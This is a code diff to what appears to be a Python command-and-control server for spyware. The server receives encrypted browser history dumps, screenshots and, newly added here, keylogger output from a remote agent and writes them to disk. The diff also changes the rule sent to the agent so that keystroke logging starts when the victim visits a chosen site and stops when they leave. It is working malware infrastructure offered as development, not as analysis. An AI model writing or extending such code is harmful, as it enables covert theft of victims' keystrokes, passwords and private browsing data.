@@ -1,3 +1,4 @@
+from datetime import date, datetime
 import secrets
 import socket
 import os
@@ -255,12 +256,14 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                     
                 outputb = decrypted_output
                 print(f"Final decrypted size: {len(outputb)} bytes")
+                
                 if Protobuftype == "SimpleStringOutput":
                     outputt = Serialize_pb2.SimpleStringOutput()
                     outputt.ParseFromString(outputb)
                     print("Output: " + outputt.Output)
                     print("Condition: " + outputt.RuleIndicator.Condition)
                     print("Action: " + outputt.RuleIndicator.Action)
+                
                 elif Protobuftype == "HistoryDumpOutput":
                     outputt = Serialize_pb2.HistoryDumpOutput()
                     outputt.ParseFromString(outputb)
@@ -277,6 +280,7 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                     with open(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile, "History Dumps", timee, "HistoryDump.sqlite"), "wb") as history_file:
                         history_file.write(outputt.HistoryFile)
                     print("History File Size: " + str(len(outputt.HistoryFile)))
+                
                 elif Protobuftype == "ScreenShotOutput":
                     outputt = Serialize_pb2.ScreenShotOutput()
                     outputt.ParseFromString(outputb)
@@ -286,6 +290,19 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                     os.mkdir(os.path.join(current_dir, "ScreenShots", timee))
                     with open(os.path.join(current_dir, "ScreenShots", timee, "screenshot.png"), "wb") as screenshot:
                         screenshot.write(outputt.ScreenshotFile)
+
+                elif Protobuftype == "KeyLoggerOutput":
+                    print("IT WORKS")
+                    outputt = Serialize_pb2.KeyLoggerOutput()
+                    outputt.ParseFromString(outputb)
+                    date = datetime.today().strftime('%Y-%m-%d')
+                    if not os.path.exists(os.path.join(current_dir, "KeyLogs")):
+                        os.mkdir(os.path.join(current_dir, "KeyLogs"))
+                    if not os.path.exists(os.path.join(current_dir, "KeyLogs", date)):
+                        os.mkdir(os.path.join(current_dir, "KeyLogs", date))
+
+                    with open(os.path.join(current_dir, "KeyLogs", date, "keylog.txt"), "a") as keylog:
+                        keylog.write(outputt.Log)
                     
 
 def CommandTheAgent(conn, symmetricKey):
@@ -393,7 +410,8 @@ def main(oldKey):
                                         conn.send(ConvertToClientReadableMessage(encrypt(b'yes', symmetricKey)).decode().encode('utf-8'))
                                         link = base62.encodebytes(b'http://example.com/rules.xml')
                                         # + b'"' + link.encode('utf-8') + b'"'
-                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{System.ScreenShotDesktop()}</if><if>[Browser.IsPrivateMode()]{<every>[1]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
+                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{System.StartKeyLog()}</if><if>[Browser.CurrentSite() != "BpvTv9A46Pl6Ent"]{System.StopKeyLog()}</if></rule>', symmetricKey)).decode().encode('utf-8'))
+                                        # conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{System.ScreenShotDesktop()}</if><if>[Browser.IsPrivateMode()]{<every>[1]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                         #conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.IsPrivateMode()]{<every>[1]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                     CommandTheAgent(conn, symmetricKey)
                                 elif msg1 == oldKey:
